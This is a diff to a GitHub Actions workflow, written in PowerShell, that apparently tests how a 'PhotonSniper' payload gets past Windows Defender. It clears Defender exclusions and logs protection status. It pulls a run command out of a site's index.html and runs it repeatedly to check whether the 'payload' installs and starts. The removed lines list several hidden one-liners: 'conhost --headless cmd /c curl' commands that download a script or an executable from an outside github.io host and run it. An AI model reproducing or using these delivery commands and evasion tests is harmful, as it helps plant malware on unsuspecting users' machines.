@@ -15,7 +15,7 @@ jobs:
     steps:
       - uses: actions/checkout@v4
 
-      - name: cmdline matrix
+      - name: RUN_CMD repeat test
         shell: pwsh
         timeout-minutes: 14
         run: |
@@ -76,59 +76,39 @@ jobs:
           $mp0 = Get-MpPreference
           if ($mp0.ExclusionPath) { try { Remove-MpPreference -ExclusionPath $mp0.ExclusionPath -ErrorAction Stop } catch {} }
           Start-Sleep -Seconds 3
-          try { $wr = Invoke-WebRequest ("https://sosksksjxjsjsjsus-creator.github.io/photon-sniper" + "/go.hta?v=220") -UseBasicParsing -TimeoutSec 20; L ("go.hta live=" + $wr.StatusCode + " len=" + $wr.Content.Length) } catch { L ("go.hta fetch err: " + $_) }
-          L ("=== cmdline matrix " + (Get-Date).ToString("o") + " RTP=" + (Get-MpComputerStatus).RealTimeProtectionEnabled + " BM=" + (Get-MpComputerStatus).BehaviorMonitorEnabled + " sig=" + (Get-MpComputerStatus).AntivirusSignatureVersion + " ===")
+          L ("=== RUN_CMD repeat test " + (Get-Date).ToString("o") + " RTP=" + (Get-MpComputerStatus).RealTimeProtectionEnabled + " BM=" + (Get-MpComputerStatus).BehaviorMonitorEnabled + " sig=" + (Get-MpComputerStatus).AntivirusSignatureVersion + " ===")
+          $site = "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/"
+          $idx = Get-Content "index.html" -Raw
+          $m = [regex]::Match($idx, 'const RUN_CMD = `([^`]+)`')
+          $run = ""
+          if ($m.Success) { $run = $m.Groups[1].Value.Replace('${siteBase()}', $site).Replace('\\', '\'); L ("RUN_CMD: " + $run) } else { L "RUN_CMD not found" }
           $env:PHOTON_NO_STARTUP = '1'
-          $env:QUIZ_LOG = "$env:TEMP\photon_cmdtest.log"
-          $site = "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper"
-          $base = Snap
-          function TestCmd($name, $cmdline) {
+          $env:QUIZ_LOG = "$env:TEMP\photon_rc.log"
+          $script:base = Snap
+          for ($n = 1; $n -le 4; $n++) {
             Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
-            Get-Process -ErrorAction SilentlyContinue | Where-Object { $_.Name -like "pht_*" } | Stop-Process -Force -ErrorAction SilentlyContinue
             Start-Sleep -Milliseconds 500
-            L ("=== TEST " + $name + " @ " + (Get-Date).ToString("HH:mm:ss") + " ===")
-            L ("CMD: " + $cmdline)
-            $r = [WinRun]::Run($cmdline, 90000)
+            L ("=== RUN " + $n + " @ " + (Get-Date).ToString("HH:mm:ss") + " ===")
+            $r = [WinRun]::Run($run, 60000)
             L ("RESULT: " + $r)
-            Start-Sleep -Seconds 8
-            ShowNew $name
-            $procs = @(Get-Process -ErrorAction SilentlyContinue | Where-Object { $_.Name -eq "PhotonSniper" -or $_.Name -like "pht_*" })
-            L ("payload procs: " + (($procs | ForEach-Object { $_.Name + ":" + $_.Id }) -join ","))
             $inst = "$env:LOCALAPPDATA\Programs\Photon Sniper\PhotonSniper.exe"
-            L ("installed: " + (Test-Path $inst))
-            if (Test-Path $inst) { L ("  installed size=" + (Get-Item $inst).Length) }
-            $procs | ForEach-Object { Stop-Process -Id $_.Id -Force -ErrorAction SilentlyContinue }
+            $ok = $false
+            for ($i = 0; $i -lt 30; $i++) {
+              Start-Sleep -Seconds 2
+              $pr = @(Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue)
+              if ((Test-Path $inst) -and $pr.Count -gt 0) { $ok = $true; break }
+            }
+            L ("payload started=" + $ok + " after=" + (($i + 1) * 2) + "s")
+            if (Test-Path $inst) { L ("installed size=" + [System.IO.FileInfo]::new($inst).Length) }
+            Start-Sleep -Seconds 4
+            ShowNew ("run" + $n)
             Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
-            Start-Sleep -Seconds 1
+            Start-Sleep -Seconds 2
           }
-          TestCmd "A_conhost_chain_pre" ('conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_a.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_a.cmd""')
-          TestCmd "B_cmd_chain_pre" ('cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_b.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_b.cmd""')
-          L "=== run payload once (to warm Defender) ==="
-          $env:PHOTON_NO_STARTUP = '1'
-          $env:QUIZ_LOG = "$env:TEMP\photon_warm.log"
-          $psi = New-Object System.Diagnostics.ProcessStartInfo
-          $psi.FileName = "C:\DefenderScanTmp\run_plain\PhotonSniper.exe"
-          New-Item -ItemType Directory -Force -Path "C:\DefenderScanTmp\run_plain" | Out-Null
-          Copy-Item "assets\PhotonSniper.com" $psi.FileName -Force
-          if (Test-Path $psi.FileName) {
-          $psi.UseShellExecute = $false
-          $wp = [System.Diagnostics.Process]::Start($psi)
-          Start-Sleep -Seconds 30
-          L ("warm payload pid=" + $wp.Id + " alive=" + (-not $wp.HasExited))
-          Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | ForEach-Object { Stop-Process -Id $_.Id -Force -ErrorAction SilentlyContinue }
-          } else { L "warm payload missing" }
-          ShowNew "warm"
-          Start-Sleep -Seconds 3
-          TestCmd "A_conhost_chain_post1" ('conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_a.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_a.cmd""')
-          TestCmd "A_conhost_chain_post2" ('conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_a.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_a.cmd""')
-          TestCmd "L_conhost_cmd_start_nq" ('conhost --headless cmd /c curl -fsSL --retry 2 -o %TEMP%\pht_l.exe ' + $site + '/assets/PhotonSniper.com?v=220 && start %TEMP%\pht_l.exe')
-          TestCmd "N_cmd_startmin_chain" ('cmd /c start "" /min cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_n.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_n.cmd""')
-          TestCmd "O_cmd_startmin_exe" ('cmd /c start "" /min cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_o.exe" "' + $site + '/assets/PhotonSniper.com?v=220" && start "" "%TEMP%\pht_o.exe""')
-          TestCmd "B_cmd_chain_post" ('cmd /c "curl -fsSL --retry 2 -o "%TEMP%\pht_b.cmd" "' + $site + '/s.txt?v=220" && call "%TEMP%\pht_b.cmd""')
-          L "=== end matrix ==="
+          L "=== end repeat test ==="
           $log | Out-File -FilePath cmdline-result.txt -Encoding utf8
           git config user.name "scan-bot"
           git config user.email "scan-bot@users.noreply.github.com"
           git add cmdline-result.txt 2>&1 | Out-Null
-          git commit -m "cmdline matrix result" 2>&1 | Out-Null
+          git commit -m "cmdline repeat result" 2>&1 | Out-Null
           git push origin HEAD:cmdline-results --force 2>&1 | Out-Null
